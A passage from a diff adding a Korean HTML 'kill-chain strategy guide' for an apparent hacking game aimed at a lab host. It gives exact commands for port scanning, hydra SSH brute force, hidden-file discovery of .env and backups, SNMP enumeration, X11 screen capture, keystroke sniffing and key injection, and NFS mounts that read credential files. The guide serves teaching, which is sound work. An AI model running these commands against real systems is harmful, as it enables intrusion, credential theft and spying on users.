@@ -1,0 +1,1055 @@
+<!doctype html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>전략서 · 창과 방패</title>
+<meta name="description" content="창과 방패 — 킬체인 전략서. 모든 공격 경로의 명령어·옵션·해설과 방어 대책을 한눈에.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Black+Han+Sans&family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans+KR:wght@400;500;700&display=swap">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<style>
+:root{
+  color-scheme:dark;
+  --night:#0e131c;--panel:rgba(14,19,28,.84);--solid:#141b27;
+  --line:rgba(241,237,228,.16);--ink:#f1ede4;--muted:#9aa3b2;
+  --red:#e8553f;--blue:#4fb3e8;--honey:#f2b33d;--ok:#6fd49a;
+  --display:"Black Han Sans","IBM Plex Sans KR","Apple SD Gothic Neo","Malgun Gothic",system-ui,sans-serif;
+  --body:"IBM Plex Sans KR","Apple SD Gothic Neo","Malgun Gothic",system-ui,sans-serif;
+  --mono:"IBM Plex Mono",ui-monospace,Menlo,Consolas,monospace;
+}
+*{box-sizing:border-box;margin:0}
+html{background:#07090e}
+body{font-family:var(--body);color:var(--ink);line-height:1.6;min-height:100vh;background:#07090e}
+a{color:var(--blue);text-decoration:none}
+a:hover{text-decoration:underline}
+
+.topbar{position:sticky;top:0;z-index:20;display:flex;align-items:center;gap:10px;padding:12px 16px;background:rgba(7,9,14,.94);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.topbar .back{display:inline-flex;align-items:center;gap:5px;border:1.5px solid var(--line);background:var(--panel);border-radius:999px;padding:7px 14px;font-size:13px;font-weight:700;color:var(--ink);cursor:pointer;text-decoration:none}
+.topbar .back:hover{border-color:var(--honey);text-decoration:none}
+.topbar .brand{font-family:var(--display);font-size:20px;letter-spacing:.5px}
+.topbar .brand .s{color:var(--red)} .topbar .brand .b{color:var(--blue)}
+
+.wrap{max-width:960px;margin:0 auto;padding:24px 16px 80px}
+h1{font-family:var(--display);font-weight:400;font-size:28px;margin-bottom:4px}
+.subtitle{color:var(--muted);font-size:14px;margin-bottom:20px;line-height:1.5}
+
+/* 주 탭 (창/방패) */
+.main-tabs{display:flex;gap:0;border-bottom:2px solid var(--line);margin-bottom:24px}
+.main-tab{flex:1;padding:12px 0;text-align:center;font-size:15px;font-weight:700;cursor:pointer;border:0;background:0;color:var(--muted);border-bottom:3px solid transparent;margin-bottom:-2px;transition:.15s}
+.main-tab:hover{color:var(--ink)}
+.main-tab.on[data-tab="red"]{color:var(--red);border-bottom-color:var(--red)}
+.main-tab.on[data-tab="blue"]{color:var(--blue);border-bottom-color:var(--blue)}
+
+/* 하위 탭 (외부/내부) */
+.sub-tabs{display:flex;gap:6px;margin-bottom:18px}
+.sub-tab{font-size:13px;padding:6px 14px;border-radius:999px;border:1.5px solid var(--line);background:var(--panel);cursor:pointer;font-weight:700;color:var(--muted);transition:.15s}
+.sub-tab:hover{color:var(--ink);border-color:var(--muted)}
+.sub-tab.on{background:var(--blue);color:#0e131c;border-color:var(--blue)}
+
+.tab-panel{display:none} .tab-panel.show{display:block}
+
+/* 킬체인 카드 */
+.kc-card{background:var(--solid);border:1px solid var(--line);border-radius:14px;margin-bottom:16px;overflow:hidden;transition:border-color .2s}
+.kc-card:hover{border-color:var(--muted)}
+.kc-head{display:flex;align-items:center;gap:10px;padding:14px 16px;cursor:pointer;user-select:none;list-style:none}
+.kc-head::-webkit-details-marker{display:none}
+.kc-head::before{content:'▸';font-size:12px;color:var(--muted);transition:transform .2s;flex:none}
+.kc-card[open] .kc-head::before{transform:rotate(90deg)}
+.kc-nm{font-weight:700;font-size:16px;flex:1;min-width:0}
+.kc-tags{display:flex;flex-wrap:wrap;gap:4px}
+.kc-tag{font-size:10.5px;padding:2px 7px;border-radius:4px;font-weight:600;white-space:nowrap}
+.kc-tag.atk{background:rgba(232,85,63,.15);color:var(--red)}
+.kc-tag.def{background:rgba(79,179,232,.15);color:var(--blue)}
+
+.kc-body{padding:0 16px 16px}
+
+/* 개요 */
+.kc-overview{margin-bottom:14px;padding:10px 12px;border-radius:8px;background:rgba(242,179,61,.06);border:1px solid rgba(242,179,61,.15);font-size:13px;line-height:1.6}
+.kc-overview b{color:var(--honey)}
+
+/* 단계 (스텝) */
+.kc-steps{margin-bottom:14px}
+.kc-steps h4{font-size:12px;text-transform:uppercase;letter-spacing:.5px;color:var(--muted);margin-bottom:8px}
+.step{display:flex;gap:10px;margin-bottom:8px;padding:8px 10px;border-radius:8px;background:var(--night);border:1px solid rgba(255,255,255,.04)}
+.step-num{flex:none;width:24px;height:24px;border-radius:50%;display:grid;place-items:center;font-size:11px;font-weight:700}
+.step-num.r{background:rgba(232,85,63,.2);color:var(--red)}
+.step-num.b{background:rgba(79,179,232,.2);color:var(--blue)}
+.step-body{flex:1;min-width:0;font-size:13px}
+
+/* 명령어 블록 */
+.cmd-section{margin-bottom:14px}
+.cmd-section h4{font-size:12px;text-transform:uppercase;letter-spacing:.5px;color:var(--muted);margin-bottom:8px}
+.cmd-block{margin-bottom:10px;border:1px solid var(--line);border-radius:10px;overflow:hidden;background:var(--night)}
+.cmd-header{display:flex;align-items:center;gap:8px;padding:8px 12px;background:rgba(255,255,255,.03);border-bottom:1px solid rgba(255,255,255,.04);cursor:pointer;user-select:none;list-style:none}
+.cmd-header::-webkit-details-marker{display:none}
+.cmd-header::before{content:'▸';font-size:10px;color:var(--muted);transition:transform .15s}
+.cmd-block[open] .cmd-header::before{transform:rotate(90deg)}
+.cmd-name{font-family:var(--mono);font-size:13px;font-weight:700;color:var(--ok)}
+.cmd-desc{font-size:12px;color:var(--muted);margin-left:auto}
+.cmd-inner{padding:10px 12px}
+.cmd-syntax{font-family:var(--mono);font-size:12.5px;padding:8px 10px;border-radius:6px;background:rgba(0,0,0,.3);border:1px solid rgba(255,255,255,.06);margin-bottom:8px;line-height:1.5;white-space:pre-wrap;word-break:break-all;color:var(--ok)}
+.cmd-syntax .opt{color:var(--honey)}
+.cmd-syntax .val{color:var(--blue)}
+.cmd-note{font-size:12px;color:var(--muted);line-height:1.5;margin-bottom:6px}
+.cmd-note b{color:var(--ink)}
+.cmd-warn{font-size:12px;color:var(--red);line-height:1.5;padding:6px 8px;border-radius:6px;background:rgba(232,85,63,.08);border:1px solid rgba(232,85,63,.15);margin-top:6px}
+
+/* 방어 대책 */
+.def-section{margin-bottom:14px}
+.def-section h4{font-size:12px;text-transform:uppercase;letter-spacing:.5px;color:var(--muted);margin-bottom:8px}
+.def-list{list-style:none;padding:0}
+.def-item{display:flex;gap:8px;margin-bottom:6px;padding:8px 10px;border-radius:8px;background:var(--night);border:1px solid rgba(255,255,255,.04);font-size:13px}
+.def-icon{flex:none;font-size:16px;line-height:1}
+.def-text{flex:1;min-width:0}
+.def-text b{color:var(--blue)}
+
+/* ATT&CK */
+.atk-ref{margin-top:12px;padding:10px 12px;border-radius:8px;background:rgba(79,179,232,.06);border:1px solid rgba(79,179,232,.12)}
+.atk-ref h4{font-size:12px;color:var(--blue);margin-bottom:6px;text-transform:uppercase;letter-spacing:.5px}
+.atk-row{display:flex;gap:8px;align-items:baseline;margin-bottom:4px;font-size:12px}
+.atk-id{font-family:var(--mono);font-weight:700;color:var(--blue);min-width:70px}
+.atk-nm{color:var(--ink);font-weight:600}
+.atk-ds{color:var(--muted)}
+
+/* 개념 사전 */
+.codex-card{background:var(--solid);border:1px solid var(--line);border-radius:10px;margin-bottom:8px;overflow:hidden}
+.codex-head{display:flex;align-items:center;gap:8px;padding:10px 12px;cursor:pointer;user-select:none;list-style:none}
+.codex-head::-webkit-details-marker{display:none}
+.codex-head::before{content:'▸';font-size:10px;color:var(--muted);transition:transform .15s}
+.codex-card[open] .codex-head::before{transform:rotate(90deg)}
+.codex-nm{font-weight:700;font-size:13px}
+.codex-body{padding:0 12px 10px;font-size:12.5px;color:var(--muted);line-height:1.6}
+
+/* 반응형 */
+@media(max-width:600px){
+  h1{font-size:22px}
+  .kc-nm{font-size:14px}
+  .kc-tags{display:none}
+  .main-tab{font-size:13px;padding:10px 0}
+}
+</style>
+</head>
+<body>
+
+<div class="topbar">
+  <a class="back" href="/incident.html">← 작전실</a>
+  <div class="brand"><span class="s">전략</span><span class="b">서</span></div>
+</div>
+
+<div class="wrap">
+  <h1>킬체인 전략서</h1>
+  <p class="subtitle">모든 공격 경로의 작동 원리, 명령어(옵션·값), 해설, 그리고 방어 대책까지.<br>창이 진화하면 방패도 진화합니다.</p>
+
+  <div class="main-tabs">
+    <button class="main-tab on" data-tab="red">🗡️ 창 · 공격 전략</button>
+    <button class="main-tab" data-tab="blue">🛡️ 방패 · 방어 전략</button>
+  </div>
+
+  <!-- ═══════════════════ 창 (RED) ═══════════════════ -->
+  <div class="tab-panel show" id="panelRed">
+    <div class="sub-tabs">
+      <button class="sub-tab on" data-sub="ext">🌐 외부 공격 경로 (11)</button>
+      <button class="sub-tab" data-sub="int">⬆️ 내부 권한 상승 (9)</button>
+    </div>
+
+    <!-- ── 외부 공격 경로 ── -->
+    <div class="tab-panel show" id="redExt">
+
+      <!-- web_recon -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">🌐 사용자 열거</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1589</span><span class="kc-tag atk">T1078.001</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> 웹 서버를 발견하고 로그인 페이지에서 사용자 이름을 열거한 뒤, 확보한 유효 계정으로 SSH 접속한다. 웹 에러 메시지의 미세한 차이(존재하는 계정 vs 존재하지 않는 계정)가 단서.</div>
+
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap으로 포트 스캔 → 웹 서버(80) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">nikto/curl로 로그인 페이지 접근, 사용자 이름 열거</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">유효 계정 확보 → SSH 로그인</span></div>
+          </div>
+
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nmap</span><span class="cmd-desc">포트 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nmap <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">열린 포트와 서비스를 나열한다. <b>PORT/STATE/SERVICE</b> 형태로 출력.</div>
+              <div class="cmd-note">포트 분류: Well-known(0~1023), Registered(1024~49151), Dynamic(49152~65535)</div>
+              <div class="cmd-warn">어려운 난이도: IDS/IPS가 포트 스캔을 탐지 (trace +2)</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nikto</span><span class="cmd-desc">웹 취약점 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nikto <span class="opt">-h</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note"><b>-h</b>: 대상 호스트 지정. 서버 버전, 취약 엔드포인트, 설정 오류를 탐지한다.</div>
+              <div class="cmd-warn">어려운 난이도: WAF(ModSecurity)가 감지, IDS 기록 (trace +1)</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">curl</span><span class="cmd-desc">HTTP 요청</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">curl <span class="val">http://ubuntu-arena/</span>
+curl <span class="val">http://ubuntu-arena/login</span></div>
+              <div class="cmd-note">웹 페이지를 가져온다. 로그인 폼, 사용자 목록, 에러 메시지 등을 확인.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">ssh</span><span class="cmd-desc">원격 접속</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">ssh <span class="val">&lt;user&gt;</span>@<span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">확보한 사용자명으로 SSH 접속. 비밀번호 프롬프트가 나타난다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- brute_force -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">🔑 비밀번호 크랙</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1110</span><span class="kc-tag atk">T1078</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> SSH 서비스를 발견한 뒤, 사용자 목록과 비밀번호 사전을 조합해 무차별 대입 공격을 실행한다. 약한 비밀번호가 단 몇 분 만에 뚫린다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → SSH(22) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">사용자 목록 확보 (열거 또는 추측)</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">hydra로 사전 대입 공격 → 비밀번호 획득</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">SSH 로그인</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nmap</span><span class="cmd-desc">포트 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nmap <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">SSH(22) 포트 오픈 여부 확인.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">hydra</span><span class="cmd-desc">SSH 무차별 대입</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">hydra <span class="opt">-l</span> <span class="val">&lt;user&gt;</span> <span class="opt">-P</span> <span class="val">/usr/share/wordlists/rockyou.txt</span> ssh://<span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note"><b>-l</b>: 로그인 사용자명 &nbsp; <b>-P</b>: 비밀번호 사전 파일 경로</div>
+              <div class="cmd-note">성공 시 <b>[22][ssh] host: ... login: ... password: ...</b> 형태로 출력.</div>
+              <div class="cmd-warn">어려운 난이도: fail2ban 감지 — 3회 실패 후 IP 300초 차단, trace +3</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">ssh</span><span class="cmd-desc">원격 접속</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">ssh <span class="val">&lt;user&gt;</span>@<span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">hydra가 찾은 비밀번호로 SSH 접속.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- web_vuln -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">🐛 취약점 스캔</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1083</span><span class="kc-tag atk">T1078.001</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> 웹 서비스의 알려진 취약점을 자동 스캐너로 탐색하고, 취약한 엔드포인트를 식별해 익스플로잇한다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → 웹 서비스 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">nikto → 취약점 스캔</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">취약한 엔드포인트 식별</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">익스플로잇 실행 → 접근</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nmap</span><span class="cmd-desc">포트 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nmap <span class="val">ubuntu-arena</span></div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nikto</span><span class="cmd-desc">취약점 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nikto <span class="opt">-h</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">서버 버전, 취약 엔드포인트, 디렉터리 인덱싱, 기본 파일 등을 탐지.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">curl</span><span class="cmd-desc">취약 엔드포인트 접근</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">curl <span class="val">http://ubuntu-arena/&lt;취약경로&gt;</span></div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">searchsploit</span><span class="cmd-desc">익스플로잇 DB 검색</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">searchsploit <span class="val">apache 2.4</span></div>
+              <div class="cmd-note">Exploit-DB에서 키워드로 공개 익스플로잇을 검색한다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- dir_enum -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">📂 경로 탐색</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1083</span><span class="kc-tag atk">T1552.001</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> 웹 서버의 숨겨진 디렉터리와 파일(.env, backup, .git)을 무작위 대입으로 탐색해 자격증명이 담긴 민감 파일을 발견한다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → 웹 서버 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">gobuster/dirb → 숨겨진 경로 탐색</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">.env, backup 등 민감 파일 발견</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">자격증명 획득 → SSH</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">gobuster</span><span class="cmd-desc">디렉터리 열거</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">gobuster dir <span class="opt">-u</span> <span class="val">http://ubuntu-arena/</span> <span class="opt">-w</span> <span class="val">/usr/share/wordlists/common.txt</span></div>
+              <div class="cmd-note"><b>dir</b>: 디렉터리 모드 &nbsp; <b>-u</b>: 대상 URL &nbsp; <b>-w</b>: 워드리스트</div>
+              <div class="cmd-note">발견된 경로는 <b>Status: 200</b>으로 표시된다.</div>
+              <div class="cmd-warn">어려운 난이도: Rate limit(429) 탐지, WAF 로그 기록 (trace +1)</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">dirb</span><span class="cmd-desc">디렉터리 열거 (대안)</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">dirb <span class="val">http://ubuntu-arena/</span></div>
+              <div class="cmd-note">gobuster와 비슷한 디렉터리 열거 도구. 기본 워드리스트 사용.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">curl</span><span class="cmd-desc">파일 내용 확인</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">curl <span class="val">http://ubuntu-arena/.env</span>
+curl <span class="val">http://ubuntu-arena/backup/</span></div>
+              <div class="cmd-note">발견된 경로의 내용을 직접 확인한다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- snmp_enum -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">📡 SNMP 열거</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1589</span><span class="kc-tag atk">T1078</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> SNMP(Simple Network Management Protocol)의 기본 community string(public)이 변경되지 않은 장비에서 시스템 정보, 사용자 목록, 프로세스 정보를 모두 추출한다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → SNMP(161/udp) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">snmp-check / ewok → community string 확인, 정보 열거</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">시스템 정보·계정 목록 추출</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">SSH 로그인</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">snmp-check</span><span class="cmd-desc">SNMP 열거</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">snmp-check <span class="opt">-c</span> <span class="val">public</span> <span class="opt">-v</span> <span class="val">1</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note"><b>-c</b>: community string &nbsp; <b>-v</b>: SNMP 버전</div>
+              <div class="cmd-note">시스템 정보(sysDescr), 사용자 목록(userTable), 네트워크 인터페이스, TCP 포트를 열거.</div>
+              <div class="cmd-note">OID(Object Identifier): SNMP에서 모든 정보에 붙는 고유 번호표.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">ewok</span><span class="cmd-desc">NSA/TAO SNMP 도구</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">ewok <span class="opt">-c</span> <span class="val">public</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">Shadow Brokers가 유출한 NSA TAO의 SNMP 악용 도구. OID 트리를 체계적으로 순회하며 5단계로 정보를 추출한다.</div>
+              <div class="cmd-note">Phase 1: OID Tree Walk → Phase 2: User Extraction → Phase 3: Process Table → Phase 4: Interface/ARP → Phase 5: Write OID Check</div>
+              <div class="cmd-warn">어려운 난이도: IDS에 대량 SNMP 요청 기록 (trace +2)</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">onesixtyone</span><span class="cmd-desc">community string 스캔</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">onesixtyone <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">public/private/manager 등 기본 community string을 빠르게 스캔.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">snmpwalk</span><span class="cmd-desc">MIB 순회</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">snmpwalk <span class="opt">-v2c</span> <span class="opt">-c</span> <span class="val">public</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note">전체 MIB 트리를 순회하며 모든 OID 값을 출력한다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- x11_spy -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">🖥️ X11 첩보</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1589</span><span class="kc-tag atk">T1552.001</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> xhost +로 접근 제한이 해제된 X11 서버에 원격으로 연결해 화면을 캡처(xwd)하거나 키 입력을 도청(xspy)한다. 비밀번호 타이핑 순간이 가장 위험.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap --script=x11-access → X11(6000/tcp) 접근 가능 확인</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">xwd → 화면 캡처 / xspy → 키 입력 도청</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">xdotool로 명령 주입 → 재캡처</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">자격증명 획득 → SSH</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">nmap --script=x11-access</span><span class="cmd-desc">X11 접근 확인</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">nmap <span class="opt">--script=x11-access</span> <span class="opt">-p</span> <span class="val">6000</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note"><b>--script=x11-access</b>: NSE 스크립트로 X11 인증 상태 확인.</div>
+              <div class="cmd-note">결과가 "X server access is granted (xhost +)"면 접근 가능.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">xwd</span><span class="cmd-desc">화면 캡처</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">DISPLAY=<span class="val">&lt;IP&gt;</span>:0 xwd <span class="opt">-root</span> <span class="opt">-out</span> <span class="val">screenshot.xwd</span></div>
+              <div class="cmd-note"><b>DISPLAY</b>: 대상 X11 서버 주소 &nbsp; <b>-root</b>: 전체 화면 캡처</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">convert</span><span class="cmd-desc">이미지 변환</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">convert <span class="val">screenshot.xwd</span> <span class="val">screenshot.jpg</span></div>
+              <div class="cmd-note">ImageMagick으로 xwd → jpg/png 변환. Kali에 기본 설치.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">feh</span><span class="cmd-desc">이미지 뷰어</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">feh <span class="val">screenshot.jpg</span></div>
+              <div class="cmd-note">변환된 이미지를 화면에 표시한다.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">xspy</span><span class="cmd-desc">키 입력 도청</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">DISPLAY=<span class="val">&lt;IP&gt;</span>:0 xspy</div>
+              <div class="cmd-note">X11 전용 키스트로크 스니퍼. 타겟이 타이핑하는 비밀번호·명령어가 실시간으로 노출.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">xdotool</span><span class="cmd-desc">원격 키 입력</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">DISPLAY=<span class="val">&lt;IP&gt;</span>:0 xdotool key <span class="val">&lt;keys&gt;</span></div>
+              <div class="cmd-note">X11 서버에 가상 키입력/마우스 이벤트를 보내는 도구. 타겟 화면에서 명령이 실행됨.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">xev</span><span class="cmd-desc">X11 이벤트 모니터</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">DISPLAY=<span class="val">&lt;IP&gt;</span>:0 xev</div>
+              <div class="cmd-note">X 서버의 모든 이벤트(키 입력, 마우스, 포커스)를 실시간 모니터링. 원격 키로거로 활용 가능.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- nfs_mount -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">💾 NFS 탐색</span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1589</span><span class="kc-tag atk">T1552.001</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> NFS(Network File System) 공유 디렉터리가 모든 호스트(*)에 열려 있고 no_root_squash 옵션이면, 인증 없이 원격 마운트해 root 권한으로 모든 파일에 접근한다.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → NFS(2049/tcp) 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">showmount -e → 공유 목록 확인</span></div>
+            <div class="step"><span class="step-num r">3</span><span class="step-body">mount → 공유 마운트</span></div>
+            <div class="step"><span class="step-num r">4</span><span class="step-body">자격증명 파일 발견 → SSH</span></div>
+          </div>
+          <div class="cmd-section"><h4>📋 명령어 리스트</h4>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">showmount</span><span class="cmd-desc">NFS 공유 목록</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">showmount <span class="opt">-e</span> <span class="val">ubuntu-arena</span></div>
+              <div class="cmd-note"><b>-e</b>: export 목록 표시. <b>*</b>는 모든 호스트에 공개를 의미.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">mount</span><span class="cmd-desc">NFS 마운트</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">mount <span class="opt">-t nfs</span> <span class="val">&lt;IP&gt;</span>:<span class="val">/srv/backup</span> <span class="val">/mnt</span></div>
+              <div class="cmd-note"><b>-t nfs</b>: NFS 타입 지정. 마운트 후 <b>ls /mnt</b>로 파일 목록 확인.</div>
+            </div></details>
+            <details class="cmd-block"><summary class="cmd-header"><span class="cmd-name">cat</span><span class="cmd-desc">파일 읽기</span></summary><div class="cmd-inner">
+              <div class="cmd-syntax">cat <span class="val">/mnt/.ssh_creds.bak</span></div>
+              <div class="cmd-note">마운트된 공유에서 자격증명 파일을 읽는다.</div>
+            </div></details>
+          </div>
+        </div>
+      </details>
+
+      <!-- ftp_upload -->
+      <details class="kc-card">
+        <summary class="kc-head">
+          <span class="kc-nm">📤 FTP 업로드 <small style="color:var(--red)">(극상)</small></span>
+          <span class="kc-tags"><span class="kc-tag atk">T1595</span><span class="kc-tag atk">T1105</span><span class="kc-tag atk">T1078</span></span>
+        </summary>
+        <div class="kc-body">
+          <div class="kc-overview"><b>원리:</b> FTP로 Solaris CDE 익스플로잇 파일을 타겟에 업로드하고, SSH로 접속해 익스플로잇을 실행한다. 외부 → 내부 연계 공격의 전형적인 패턴.</div>
+          <div class="kc-steps"><h4>🗡️ 공격 흐름</h4>
+            <div class="step"><span class="step-num r">1</span><span class="step-body">nmap → FTP(21) + SSH 발견</span></div>
+            <div class="step"><span class="step-num r">2</span><span class="step-body">FTP 로그인 → 익스플로잇 파일 업로드</span></div>
